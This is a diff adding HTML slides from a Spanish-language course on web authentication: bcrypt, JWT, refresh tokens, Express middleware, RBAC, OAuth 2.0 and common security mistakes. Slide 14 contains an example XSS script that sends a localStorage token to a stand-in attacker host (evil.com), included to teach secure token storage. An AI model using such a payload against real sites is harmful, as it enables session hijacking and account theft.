+        <div class="et">🥇 Argon2id — recomendación OWASP</div>
+        <div class="ed">Ganador del Password Hashing Competition. Resistente a ataques con GPU/ASIC. Para el curso usamos bcrypt por simplicidad, pero <strong>en producción real</strong>: Argon2id.</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 5 — bcrypt CÓDIGO ═══ -->
+<div class="slide" data-i="5">
+  <div class="eyebrow">02 · Contraseñas</div>
+  <h2 class="stitle">bcrypt en la práctica</h2>
+  <div class="two-col">
+    <div class="col">
+      <span class="code-file">registrar usuario — hashear ANTES de guardar</span>
+      <pre class="cb"><span class="k">import</span> bcrypt <span class="k">from</span> <span class="s">'bcryptjs'</span>;
+
+<span class="k">async function</span> <span class="fn">registrar</span>(username, password) {
+<span class="hl">  <span class="k">const</span> salt = <span class="k">await</span> bcrypt.<span class="fn">genSalt</span>(<span class="v">12</span>);
+  <span class="k">const</span> hash = <span class="k">await</span> bcrypt.<span class="fn">hash</span>(password, salt);</span>
+
+  <span class="k">const</span> u = <span class="k">await</span> Usuario.<span class="fn">create</span>({
+    username,
+    password: hash   <span class="c">// ← se guarda el HASH</span>
+  });
+  <span class="k">return</span> u;
+}</pre>
+      <span class="code-file" style="margin-top:14px;display:inline-block">login — comparar con el hash guardado</span>
+      <pre class="cb"><span class="k">const</span> u = <span class="k">await</span> Usuario.<span class="fn">findOne</span>({ where:{ username } });
+<span class="k">if</span> (!u) <span class="k">return null</span>;
+
+<span class="hl"><span class="k">const</span> ok = <span class="k">await</span> bcrypt.<span class="fn">compare</span>(password, u.password);</span>
+<span class="k">if</span> (!ok) <span class="k">return null</span>;
+
+<span class="k">return</span> u;</pre>
+    </div>
+    <div class="col">
+      <div class="card" style="margin-bottom:12px">
+        <div class="ct">🧂 ¿Qué es el salt?</div>
+        <div class="cd">Un valor aleatorio único que se concatena a la contraseña ANTES de hashear. Garantiza que dos usuarios con la misma password tengan hashes diferentes — y rompe los <strong>rainbow tables</strong>.</div>
+      </div>
+      <div class="card" style="margin-bottom:12px">
+        <div class="ct">⚙️ Cost factor (12)</div>
+        <div class="cd">Cada incremento <strong>duplica</strong> el tiempo de cómputo. 12 es el recomendado en 2026. Si en 5 años los procesadores mejoran, subís a 13 o 14.</div>
+      </div>
+      <div class="quote bad">❌ <strong>Error frecuente:</strong> intentar hashear en el frontend antes de enviar al backend. NO sirve — el atacante ve el hash en el network tab y lo reenvía. El hash <strong>SIEMPRE</strong> se hace en el servidor.</div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 6 — JWT INTRO ═══ -->
+<div class="slide" data-i="6">
+  <div class="eyebrow">03 · JSON Web Token</div>
+  <h2 class="stitle">¿Qué es un JWT?</h2>
+  <p class="lead">Un <strong style="color:var(--acc2)">JSON Web Token</strong> (RFC 7519) es un estándar para transmitir información firmada digitalmente entre partes. Es <strong>autocontenido</strong>: lleva los datos del usuario dentro y se valida sin consultar la BD.</p>
+
+  <div class="grid g3" style="margin-bottom:18px">
+    <div class="card ani-1">
+      <div class="ci">📦</div>
+      <div class="ct">Autocontenido</div>
+      <div class="cd">Lleva la info del usuario (id, rol, permisos) en su interior. El servidor no necesita guardar sesiones.</div>
+    </div>
+    <div class="card ani-2">
+      <div class="ci">✍️</div>
+      <div class="ct">Firmado, NO encriptado</div>
+      <div class="cd">Cualquiera puede leer el contenido. La firma garantiza que <strong>nadie lo modificó</strong>. No es secreto — es íntegro.</div>
+    </div>
+    <div class="card ani-3">
+      <div class="ci">⏱️</div>
+      <div class="ct">Con expiración (exp)</div>
+      <div class="cd">Un JWT tiene fecha de vencimiento. Si vence, el servidor lo rechaza. Por eso usamos refresh tokens.</div>
+    </div>
+  </div>
+
+  <div class="quote bad ani-4">⚠️ <strong>OJO con esto:</strong> el payload del JWT se decodifica con <code style="font-family:var(--mono)">atob()</code> en el navegador en 2 segundos. <strong>NUNCA</strong> pongas contraseñas, tarjetas o datos sensibles ahí dentro. Está codificado en Base64URL, NO encriptado.</div>
+</div>
+
+<!-- ═══ SLIDE 7 — JWT ANATOMÍA ═══ -->
+<div class="slide" data-i="7">
+  <div class="eyebrow">03 · JSON Web Token</div>
+  <h2 class="stitle">Anatomía de un JWT — pasá el mouse por encima</h2>
+
+  <div class="jwt-anatomy" id="jwtAnatomy" title="Hover para resaltar cada parte">
+    <span class="jwt-part header" id="jwtH">eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9</span><span class="jwt-dot">.</span><span class="jwt-part payload" id="jwtP">eyJpZCI6MSwicm9sZSI6ImFkbWluIiwiaWF0IjoxNzMxMDB9</span><span class="jwt-dot">.</span><span class="jwt-part sig" id="jwtS">aH8sP_kQ7zN0vM2lT9X4uF3rE6gB1jY</span>
+  </div>
+
+  <div class="jwt-legend">
+    <div class="jwt-leg-card header">
+      <h4>1. HEADER</h4>
+      <p>Algoritmo de firma y tipo de token.</p>
+      <div class="jwt-decode">{
+  "alg": "HS256",
+  "typ": "JWT"
+}</div>
+    </div>
+    <div class="jwt-leg-card payload">
+      <h4>2. PAYLOAD (claims)</h4>
+      <p>Datos del usuario. <strong>Decodificable</strong>, no encriptado.</p>
+      <div class="jwt-decode">{
+  "id": 1,
+  "role": "admin",
+  "iat": 1731...,
+  "exp": 1731...
+}</div>
+    </div>
+    <div class="jwt-leg-card sig">
+      <h4>3. SIGNATURE</h4>
+      <p>HMAC del header+payload firmado con el secret. Garantiza integridad.</p>
+      <div class="jwt-decode">HMACSHA256(
+  base64(header) + "." +
+  base64(payload),
+  JWT_SECRET
+)</div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 8 — CICLO DE VIDA ═══ -->
+<div class="slide" data-i="8">
+  <div class="eyebrow">03 · JSON Web Token</div>
+  <h2 class="stitle">Ciclo de vida de un JWT</h2>
+
+  <div class="flow ani-1">
+    <div class="flow-actor">
+      <div class="ic">💻</div>
+      <h4>Cliente (SPA)</h4>
+      <p>React, Vue, mobile, Postman</p>
+    </div>
+    <div class="flow-steps">
+      <div class="flow-step req">1. POST /login</div>
+      <div class="flow-step res">2. { token }</div>
+      <div class="flow-step req">3. GET /api/datos<br>Bearer &lt;token&gt;</div>
+      <div class="flow-step res">4. { datos }</div>
+    </div>
+    <div class="flow-actor">
+      <div class="ic">🛡️</div>
+      <h4>Express API</h4>
+      <p>Verifica con JWT_SECRET</p>
+    </div>
+  </div>
+
+  <div class="tl" style="margin-top:18px">
+    <div class="tl-step" data-n="1"><h4>El cliente envía credenciales</h4><p>POST <code>/api/login</code> con username y password en el body.</p></div>
+    <div class="tl-step" data-n="2"><h4>El servidor verifica con bcrypt y firma el JWT</h4><p>Si las credenciales son válidas, genera el token con <code>jwt.sign(payload, JWT_SECRET, { expiresIn })</code>.</p></div>
+    <div class="tl-step" data-n="3"><h4>El cliente guarda el token y lo envía en cada request</h4><p>Header <code>Authorization: Bearer &lt;token&gt;</code>.</p></div>
+    <div class="tl-step" data-n="4"><h4>El middleware verifica la firma en cada request</h4><p><code>jwt.verify(token, JWT_SECRET)</code> — si la firma es válida, pasa al handler con <code>req.user</code> poblado.</p></div>
+    <div class="tl-step" data-n="5"><h4>El token expira</h4><p>El cliente recibe 401, pide un nuevo access token con el refresh token, o redirige al login.</p></div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 9 — IMPLEMENTACIÓN REGISTRO ═══ -->
+<div class="slide" data-i="9">
+  <div class="eyebrow">04 · Implementación</div>
+  <h2 class="stitle">Setup y ruta de registro</h2>
+  <div class="two-col">
+    <div class="col-md">
+      <span class="code-file">.env (en .gitignore SIEMPRE)</span>
+      <pre class="cb">JWT_SECRET=cadena_<span class="s">muy</span>_larga_y_aleatoria
+JWT_EXPIRES_IN=<span class="v">15m</span>
+JWT_REFRESH_SECRET=otra_<span class="s">distinta</span>
+JWT_REFRESH_EXPIRES_IN=<span class="v">7d</span></pre>
+      <span class="code-file" style="margin-top:12px;display:inline-block">instalación</span>
+      <pre class="cb">npm install jsonwebtoken bcryptjs
+              dotenv cookie-parser
+              helmet cors express-rate-limit</pre>
+      <div class="quote bad" style="margin-top:12px">🚨 <strong>Error TOP que cometen:</strong> hardcodear el JWT_SECRET en el código. Si se sube a GitHub, cualquiera puede firmar tokens válidos. <strong>Siempre</strong> en <code>.env</code>.</div>
+    </div>
+    <div class="col">
+      <span class="code-file">routes/auth.js — POST /api/register</span>
+      <pre class="cb"><span class="k">import</span> bcrypt <span class="k">from</span> <span class="s">'bcryptjs'</span>;
+<span class="k">import</span> Usuario <span class="k">from</span> <span class="s">'../models/usuario.js'</span>;
+
+router.<span class="fn">post</span>(<span class="s">'/api/register'</span>, <span class="k">async</span> (req, res) => {
+<span class="hl">  <span class="k">const</span> { username, password } = req.body; <span class="c">// whitelist</span></span>
+
+  <span class="c">// 1. ¿Existe ya?</span>
+  <span class="k">const</span> ya = <span class="k">await</span> Usuario.<span class="fn">findOne</span>({ where:{ username } });
+  <span class="k">if</span> (ya) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">400</span>)
+    .<span class="fn">json</span>({ message: <span class="s">'El usuario ya existe'</span> });
+
+  <span class="c">// 2. Hashear</span>
+<span class="hl">  <span class="k">const</span> salt = <span class="k">await</span> bcrypt.<span class="fn">genSalt</span>(<span class="v">12</span>);
+  <span class="k">const</span> hash = <span class="k">await</span> bcrypt.<span class="fn">hash</span>(password, salt);</span>
+
+  <span class="c">// 3. Crear</span>
+  <span class="k">await</span> Usuario.<span class="fn">create</span>({ username, password: hash });
+
+  res.<span class="fn">status</span>(<span class="v">201</span>).<span class="fn">json</span>({ message: <span class="s">'OK'</span> });
+});</pre>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 10 — LOGIN ═══ -->
+<div class="slide" data-i="10">
+  <div class="eyebrow">04 · Implementación</div>
+  <h2 class="stitle">Ruta de login: access token + refresh token</h2>
+  <div class="two-col">
+    <div class="col">
+      <span class="code-file">routes/auth.js — POST /api/login</span>
+      <pre class="cb">router.<span class="fn">post</span>(<span class="s">'/api/login'</span>, <span class="k">async</span> (req, res) => {
+  <span class="k">const</span> { username, password } = req.body;
+
+  <span class="k">const</span> u = <span class="k">await</span> Usuario.<span class="fn">findOne</span>({ where:{ username } });
+  <span class="k">if</span> (!u) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">401</span>)
+    .<span class="fn">json</span>({ message: <span class="s">'Credenciales inválidas'</span> });
+
+  <span class="k">const</span> ok = <span class="k">await</span> bcrypt.<span class="fn">compare</span>(password, u.password);
+  <span class="k">if</span> (!ok) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">401</span>)
+    .<span class="fn">json</span>({ message: <span class="s">'Credenciales inválidas'</span> });
+
+<span class="hl">  <span class="k">const</span> accessToken = jwt.<span class="fn">sign</span>(
+    { id: u.id, role: u.role },     <span class="c">// SIN password</span>
+    process.env.JWT_SECRET,
+    { expiresIn: <span class="s">'15m'</span> }
+  );</span>
+
+<span class="hl">  <span class="k">const</span> refreshToken = jwt.<span class="fn">sign</span>(
+    { id: u.id },
+    process.env.JWT_REFRESH_SECRET,
+    { expiresIn: <span class="s">'7d'</span> }
+  );</span>
+
+  res.<span class="fn">cookie</span>(<span class="s">'refreshToken'</span>, refreshToken, {
+    httpOnly: <span class="k">true</span>, secure: <span class="k">true</span>, sameSite: <span class="s">'Strict'</span>,
+    maxAge: <span class="v">7</span>*<span class="v">24</span>*<span class="v">60</span>*<span class="v">60</span>*<span class="v">1000</span>
+  });
+
+  res.<span class="fn">json</span>({ accessToken });
+});</pre>
+    </div>
+    <div class="col-md">
+      <div class="card" style="margin-bottom:12px">
+        <div class="ct" style="color:var(--acc2)">🔁 ¿Por qué DOS tokens?</div>
+        <div class="cd"><strong>Access (15 min):</strong> se usa en cada request. Si lo roban, daño limitado por su corta vida.<br><br><strong>Refresh (7 días):</strong> SOLO sirve para renovar el access. Va en cookie httpOnly.</div>
+      </div>
+      <div class="err-alert">
+        <div class="et">🚫 Mensaje genérico</div>
+        <div class="ed">Siempre devolver <strong>"Credenciales inválidas"</strong>, no "Usuario no existe" vs "Contraseña incorrecta". El segundo permite enumerar usuarios.</div>
+      </div>
+      <div class="err-alert">
+        <div class="et">🚫 No metas info sensible</div>
+        <div class="ed">El payload del JWT NUNCA debe llevar password, tarjetas, DNI. Es Base64 — cualquiera lo lee.</div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 11 — MIDDLEWARE AUTH ═══ -->
+<div class="slide" data-i="11">
+  <div class="eyebrow">04 · Implementación</div>
+  <h2 class="stitle">Middleware de autenticación reutilizable</h2>
+  <div class="two-col">
+    <div class="col">
+      <span class="code-file">middlewares/authenticateToken.js</span>
+      <pre class="cb"><span class="k">import</span> jwt <span class="k">from</span> <span class="s">'jsonwebtoken'</span>;
+
+<span class="k">export default function</span> <span class="fn">authenticateToken</span>(req, res, next) {
+  <span class="c">// "Authorization: Bearer &lt;token&gt;"</span>
+  <span class="k">const</span> h = req.headers.authorization;
+  <span class="k">const</span> token = h && h.<span class="fn">split</span>(<span class="s">' '</span>)[<span class="v">1</span>];
+
+  <span class="k">if</span> (!token) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">401</span>)
+    .<span class="fn">json</span>({ message: <span class="s">'Token no proporcionado'</span> });
+
+<span class="hl">  jwt.<span class="fn">verify</span>(token, process.env.JWT_SECRET, (err, decoded) => {
+    <span class="k">if</span> (err) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">403</span>)
+      .<span class="fn">json</span>({ message: <span class="s">'Token inválido o expirado'</span> });
+
+    req.user = decoded;   <span class="c">// { id, role }</span>
+    <span class="fn">next</span>();
+  });</span>
+}</pre>
+      <div class="quote">💡 Una vez verificado, <code>req.user</code> queda disponible para todos los siguientes middlewares y handlers. Esto es lo que llamamos <strong>poblar el request</strong>.</div>
+    </div>
+    <div class="col">
+      <div class="card" style="margin-bottom:12px">
+        <div class="ct">🧱 Patrón Middleware</div>
+        <div class="cd">El middleware se monta antes de los handlers que necesitan autenticación. Si falla, corta la cadena con <code>res.status(401)</code>. Si pasa, llama a <code>next()</code>.</div>
+      </div>
+      <span class="code-file">uso en rutas</span>
+      <pre class="cb"><span class="k">import</span> auth <span class="k">from</span> <span class="s">'./middlewares/authenticateToken.js'</span>;
+
+<span class="c">// Pública</span>
+app.<span class="fn">get</span>(<span class="s">'/api/articulos'</span>, getAll);
+
+<span class="c">// Protegida — requiere token válido</span>
+<span class="hl">app.<span class="fn">post</span>(<span class="s">'/api/articulos'</span>, auth, create);
+app.<span class="fn">put</span>(<span class="s">'/api/articulos/:id'</span>, auth, update);</span></pre>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 12 — RBAC AUTORIZACIÓN ═══ -->
+<div class="slide" data-i="12">
+  <div class="eyebrow">05 · Autorización</div>
+  <h2 class="stitle">RBAC — Control de Acceso Basado en Roles</h2>
+  <p class="lead">Una vez autenticado, el segundo middleware verifica si el usuario tiene el <strong>rol necesario</strong> para acceder al recurso. La info del rol viene en <code>req.user</code> (poblada por el middleware anterior).</p>
+
+  <div class="rbac-grid ani-1" style="margin-bottom:18px">
+    <div class="rbac-h">Rol</div>
+    <div class="rbac-h">GET /articulos</div>
+    <div class="rbac-h">POST /articulos</div>
+    <div class="rbac-h">PUT /articulos</div>
+    <div class="rbac-h">DELETE /articulos</div>
+
+    <div class="rbac-rol">👤 usuario</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-n">✗</div>
+    <div class="rbac-n">✗</div>
+    <div class="rbac-n">✗</div>
+
+    <div class="rbac-rol">🛒 vendedor</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-n">✗</div>
+
+    <div class="rbac-rol">👑 admin</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-y">✓</div>
+    <div class="rbac-y">✓</div>
+  </div>
+
+  <div class="two-col">
+    <div class="col">
+      <span class="code-file">middlewares/authorizeRole.js</span>
+      <pre class="cb"><span class="k">export default function</span> <span class="fn">authorizeRole</span>(...roles) {
+  <span class="k">return</span> (req, res, next) => {
+<span class="hl">    <span class="k">if</span> (!roles.<span class="fn">includes</span>(req.user.role)) {
+      <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">403</span>)
+        .<span class="fn">json</span>({ message: <span class="s">'Sin permisos'</span> });
+    }</span>
+    <span class="fn">next</span>();
+  };
+}</pre>
+    </div>
+    <div class="col">
+      <span class="code-file">composición: auth + authz</span>
+      <pre class="cb"><span class="c">// Cualquier autenticado puede ver</span>
+app.<span class="fn">get</span>(<span class="s">'/api/articulos'</span>, auth, getAll);
+
+<span class="c">// Solo admin puede eliminar</span>
+<span class="hl">app.<span class="fn">delete</span>(<span class="s">'/api/articulos/:id'</span>,
+  auth,
+  <span class="fn">authorizeRole</span>(<span class="s">'admin'</span>),
+  remove
+);</span>
+
+<span class="c">// Admin y vendedor pueden crear</span>
+app.<span class="fn">post</span>(<span class="s">'/api/articulos'</span>,
+  auth,
+  <span class="fn">authorizeRole</span>(<span class="s">'admin'</span>, <span class="s">'vendedor'</span>),
+  create
+);</pre>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 13 — REFRESH TOKEN ═══ -->
+<div class="slide" data-i="13">
+  <div class="eyebrow">06 · Refresh Tokens</div>
+  <h2 class="stitle">Patrón Access + Refresh Token</h2>
+  <p class="lead">El access token tiene vida corta (15 min) para minimizar daño si se roba. Cuando expira, el cliente usa el refresh token (almacenado en cookie httpOnly) para obtener uno nuevo SIN volver a pedir credenciales.</p>
+
+  <div class="two-col">
+    <div class="col">
+      <span class="code-file">POST /api/refresh</span>
+      <pre class="cb">router.<span class="fn">post</span>(<span class="s">'/api/refresh'</span>, (req, res) => {
+<span class="hl">  <span class="k">const</span> rt = req.cookies.refreshToken;  <span class="c">// ← cookie-parser</span></span>
+  <span class="k">if</span> (!rt) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">401</span>).<span class="fn">json</span>({...});
+
+  jwt.<span class="fn">verify</span>(rt, process.env.JWT_REFRESH_SECRET,
+    <span class="k">async</span> (err, decoded) => {
+      <span class="k">if</span> (err) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">403</span>).<span class="fn">json</span>({...});
+
+      <span class="c">// Re-consultar BD por si cambió de rol</span>
+      <span class="k">const</span> u = <span class="k">await</span> Usuario.<span class="fn">findByPk</span>(decoded.id);
+      <span class="k">if</span> (!u) <span class="k">return</span> res.<span class="fn">status</span>(<span class="v">403</span>).<span class="fn">json</span>({...});
+
+      <span class="k">const</span> nuevoAccessToken = jwt.<span class="fn">sign</span>(
+        { id: u.id, role: u.role },
+        process.env.JWT_SECRET,
+        { expiresIn: <span class="s">'15m'</span> }
+      );
+      res.<span class="fn">json</span>({ accessToken: nuevoAccessToken });
+    });
+});</pre>
+    </div>
+    <div class="col">
+      <span class="code-file">POST /api/logout</span>
+      <pre class="cb">router.<span class="fn">post</span>(<span class="s">'/api/logout'</span>, (req, res) => {
+<span class="hl">  res.<span class="fn">clearCookie</span>(<span class="s">'refreshToken'</span>, {
+    httpOnly: <span class="k">true</span>,
+    secure: <span class="k">true</span>,
+    sameSite: <span class="s">'Strict'</span>
+  });</span>
+  res.<span class="fn">json</span>({ message: <span class="s">'Sesión cerrada'</span> });
+});</pre>
+      <div class="ok-alert" style="margin-top:14px">
+        <div class="et">✅ Atributos clave de la cookie</div>
+        <div class="ed">
+          <strong>httpOnly</strong>: invisible para JavaScript (anti-XSS)<br>
+          <strong>secure</strong>: solo viaja por HTTPS<br>
+          <strong>sameSite: 'Strict'</strong>: anti-CSRF
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 14 — localStorage vs cookie ═══ -->
+<div class="slide" data-i="14">
+  <div class="eyebrow">🚨 Error Frecuente</div>
+  <h2 class="stitle">localStorage vs cookie httpOnly — el debate eterno</h2>
+  <p class="lead">El 90% de los tutoriales de YouTube guardan el JWT en <code>localStorage</code>. Es <strong>cómodo, pero peligroso</strong>. Te explico por qué.</p>
+
+  <div class="xss-demo">
+    <div class="xss-box bad">
+      <h4>❌ localStorage — accesible desde JS</h4>
+      <div class="xss-code"><span style="color:#fca5a5">// En tu app:</span>
+localStorage.setItem('token', accessToken);</div>
+      <div class="xss-arrow">↓ atacante inyecta un script ↓</div>
+      <div class="xss-code"><span style="color:#fca5a5">// XSS exitoso:</span>
+&lt;script&gt;
+  fetch('https://evil.com/steal',{
+    method:'POST',
+    body: localStorage.getItem('token')
+  });
+&lt;/script&gt;</div>
+      <p style="font-size:.74rem;color:#fca5a5;margin-top:8px"><strong>Resultado:</strong> token robado, atacante se hace pasar por el usuario.</p>
+    </div>
+    <div class="xss-box good">
+      <h4>✅ Cookie httpOnly — invisible para JS</h4>
+      <div class="xss-code"><span style="color:#6ee7b7">// Desde el backend:</span>
+res.cookie('refreshToken', token, {
+  httpOnly: true,    // ← clave
+  secure: true,
+  sameSite: 'Strict'
+});</div>
+      <div class="xss-arrow">↓ atacante intenta lo mismo ↓</div>
+      <div class="xss-code"><span style="color:#6ee7b7">// XSS falla:</span>
+&lt;script&gt;
+  document.cookie    <span style="color:#6ee7b7">// NO ve httpOnly!</span>
+  // ← cookie INVISIBLE para JS
+&lt;/script&gt;</div>
+      <p style="font-size:.74rem;color:#6ee7b7;margin-top:8px"><strong>Resultado:</strong> el atacante no puede leer la cookie desde el script.</p>
+    </div>
+  </div>
+
+  <div class="quote">⚡ <strong>Patrón recomendado:</strong> access token en memoria (variable JS, dura mientras la pestaña esté abierta) + refresh token en cookie httpOnly. Lo mejor de los dos mundos.</div>
+</div>
+
+<!-- ═══ SLIDE 15 — OAUTH 2.0 ═══ -->
+<div class="slide" data-i="15">
+  <div class="eyebrow">07 · OAuth 2.0</div>
+  <h2 class="stitle">OAuth 2.0 — Delegación de identidad</h2>
+  <p class="lead">"Iniciar sesión con Google". Nuestra app <strong>NO recibe la contraseña</strong> del usuario — recibe un token que autoriza el acceso a ciertos datos (nombre, email, foto). Google maneja la autenticación; nosotros confiamos en Google.</p>
+
+  <div class="tl">
+    <div class="tl-step" data-n="1"><h4>El usuario hace click en "Iniciar sesión con Google"</h4><p>Nuestra app redirige al <strong>Authorization Server</strong> de Google.</p></div>
+    <div class="tl-step" data-n="2"><h4>Google autentica al usuario</h4><p>Si no estaba logueado, le muestra su pantalla de login. La contraseña <strong>NUNCA</strong> pasa por nuestro servidor.</p></div>
+    <div class="tl-step" data-n="3"><h4>El usuario consiente</h4><p>"¿Permitís a 'Mi App' acceder a tu email y nombre?" → Aceptar.</p></div>
+    <div class="tl-step" data-n="4"><h4>Google redirige a nuestra app con un código</h4><p><code>https://mi-app.com/callback?code=abc123</code></p></div>
+    <div class="tl-step" data-n="5"><h4>Nuestro backend intercambia el código por un access token</h4><p>POST directo de servidor a servidor — el código NO pasa por el browser.</p></div>
+    <div class="tl-step" data-n="6"><h4>Con el token, obtenemos los datos del usuario</h4><p>GET <code>https://googleapis.com/userinfo</code> con el Bearer token.</p></div>
+  </div>
+
+  <div class="quote ani-4" style="margin-top:14px">📜 <strong>OAuth 2.1</strong> (draft) consolida las mejores prácticas: PKCE obligatorio para todos los clientes, flujo implícito deprecado. Es lo que viene.</div>
+</div>
+
+<!-- ═══ SLIDE 16 — TOP ERRORES 1 ═══ -->
+<div class="slide" data-i="16">
+  <div class="eyebrow">🚨 Errores Frecuentes</div>
+  <h2 class="stitle">Top errores de los alumnos · parte 1</h2>
+
+  <div class="err-alert">
+    <div class="et">🥇 #1 · Confundir 401 con 403</div>
+    <div class="ed"><strong>401 Unauthorized</strong> = no estás autenticado (no hay token o es inválido). <strong>403 Forbidden</strong> = estás autenticado pero NO tenés permisos. Devolver el código equivocado confunde al frontend y rompe el manejo de UX.</div>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">🥈 #2 · Hashear la contraseña en el frontend</div>
+    <div class="ed">"Total, así no la mando en texto plano por la red". Error: el atacante ve el hash en el network tab y lo reenvía como si fuera la password. <strong>El hash SIEMPRE es en el servidor.</strong> Para proteger la red, usás HTTPS.</div>
+    <span class="ec">// FRONTEND: bcrypt.hash(password) ❌</span>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">🥉 #3 · Hardcodear el JWT_SECRET</div>
+    <div class="ed">Subirlo a GitHub equivale a publicar la llave maestra. Cualquiera puede firmar tokens válidos. Va SIEMPRE en <code>.env</code> + <code>.gitignore</code>. Y si se filtró: <strong>rotar el secret YA</strong> y todos los tokens emitidos se invalidan automáticamente.</div>
+    <span class="ec">const SECRET = "miSecreto123"  // ❌</span>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">#4 · Meter datos sensibles en el payload</div>
+    <div class="ed">El payload del JWT es <strong>Base64URL, no encriptado</strong>. Cualquiera con jwt.io lo decodifica. No metas contraseñas, números de tarjeta, datos médicos. Solo lo mínimo: id, rol, expiración.</div>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">#5 · Tokens sin expiración</div>
+    <div class="ed">Un JWT eterno es una bomba de tiempo. Si se roba, el atacante tiene acceso PARA SIEMPRE. Access token: 15 min. Refresh token: 7 días. Siempre con <code>exp</code>.</div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 17 — TOP ERRORES 2 ═══ -->
+<div class="slide" data-i="17">
+  <div class="eyebrow">🚨 Errores Frecuentes</div>
+  <h2 class="stitle">Top errores · parte 2</h2>
+
+  <div class="err-alert">
+    <div class="et">#6 · Guardar el JWT en localStorage</div>
+    <div class="ed">Vulnerable a XSS. Si tu app tiene una sola vulnerabilidad XSS, todos los tokens vuelan. Cookies <code>httpOnly + secure + sameSite</code> son invisibles para JS.</div>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">#7 · Olvidar HTTPS en producción</div>
+    <div class="ed">Sin HTTPS, el token viaja en texto plano. Cualquiera en la misma red WiFi (cafetería, aeropuerto) lo intercepta con Wireshark en 30 segundos. <strong>Man-in-the-Middle</strong>.</div>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">#8 · No usar middleware — chequear el token en cada handler</div>
+    <div class="ed">Copy-paste del <code>jwt.verify()</code> en cada ruta. Resultado: una ruta sin chequeo = agujero de seguridad. <strong>Centralizar SIEMPRE</strong> en un middleware reutilizable.</div>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">#9 · Mensajes de error que enumeran usuarios</div>
+    <div class="ed">"Usuario no existe" vs "Contraseña incorrecta" le permite al atacante saber qué usernames son válidos. Devolvé <strong>siempre lo mismo</strong>: "Credenciales inválidas".</div>
+  </div>
+
+  <div class="err-alert">
+    <div class="et">#10 · No rate-limit en /login</div>
+    <div class="ed">Sin <code>express-rate-limit</code>, un atacante prueba millones de contraseñas. Limitá a 5 intentos por IP cada 15 minutos. Es UNA LÍNEA DE CÓDIGO y te ahorra ataques de fuerza bruta.</div>
+    <span class="ec">app.use('/api/login', rateLimit({ max: 5, windowMs: 15*60*1000 }))</span>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 18 — 401 vs 403 vs 500 ═══ -->
+<div class="slide" data-i="18">
+  <div class="eyebrow">📡 HTTP Status</div>
+  <h2 class="stitle">Los códigos de seguridad que tenés que dominar</h2>
+  <p class="lead">Devolver el código HTTP correcto NO es opcional. El frontend basa toda su lógica en estos códigos. Confundirlos rompe la UX y confunde al consumidor de la API.</p>
+
+  <div class="status-grid">
+    <div class="status-card s401">
+      <div class="num">401</div>
+      <div class="lbl">Unauthorized</div>
+      <div class="desc">No hay token. Token vencido. Token mal firmado. <strong>NO TE CONOZCO.</strong></div>
+    </div>
+    <div class="status-card s403">
+      <div class="num">403</div>
+      <div class="lbl">Forbidden</div>
+      <div class="desc">Token válido pero el rol no alcanza. <strong>SÉ QUIÉN SOS PERO NO PODÉS.</strong></div>
+    </div>
+    <div class="status-card s500">
+      <div class="num">500</div>
+      <div class="lbl">Internal Error</div>
+      <div class="desc">Algo se rompió en el servidor. <strong>NUNCA</strong> devolver 500 ante credenciales malas — es 401.</div>
+    </div>
+  </div>
+
+  <div class="dual" style="margin-top:18px">
+    <div class="wrong">
+      <h5>❌ Mal</h5>
+      <p style="font-size:.78rem;color:var(--muted);line-height:1.6">Si la ruta requiere autenticación y el usuario no manda token: devolver <strong>500</strong> "algo falló". El front no sabe si reintentar, hacer logout o mostrar error genérico.</p>
+    </div>
+    <div class="right">
+      <h5>✅ Bien</h5>
+      <p style="font-size:.78rem;color:var(--muted);line-height:1.6">401 → el front sabe que tiene que refrescar el token o redirigir a login. 403 → el front sabe que el usuario está logueado pero no tiene permisos, muestra "No autorizado".</p>
+    </div>
+  </div>
+</div>
+
+<!-- ═══ SLIDE 19 — ASPECTOS CRÍTICOS ═══ -->
+<div class="slide" data-i="19">
+  <div class="eyebrow">🔒 Buenas Prácticas</div>
+  <h2 class="stitle">Aspectos críticos de seguridad con JWT</h2>
+  <table class="comp-table">
+    <thead><tr><th>Aspecto</th><th>Regla</th><th>¿Por qué?</th></tr></thead>
+    <tbody>
+      <tr>
+        <td><strong style="color:#fcd34d">🔑 JWT_SECRET</strong></td>
+        <td>Largo, complejo, aleatorio. En <code>.env</code>.</td>
+        <td>Si se compromete, toda la seguridad cae. Genera tokens válidos cualquiera.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#6ee7b7">🔐 HTTPS / TLS</strong></td>
+        <td>OBLIGATORIO en producción.</td>
+        <td>Sin HTTPS, el token viaja en claro. Man-in-the-Middle.</td>
+      </tr>
+      <tr>
+        <td><strong style="color:#93c5fd">⏱️ Expiración</strong></td>
+        <td>Access: 15min. Refresh: 7d.</td>
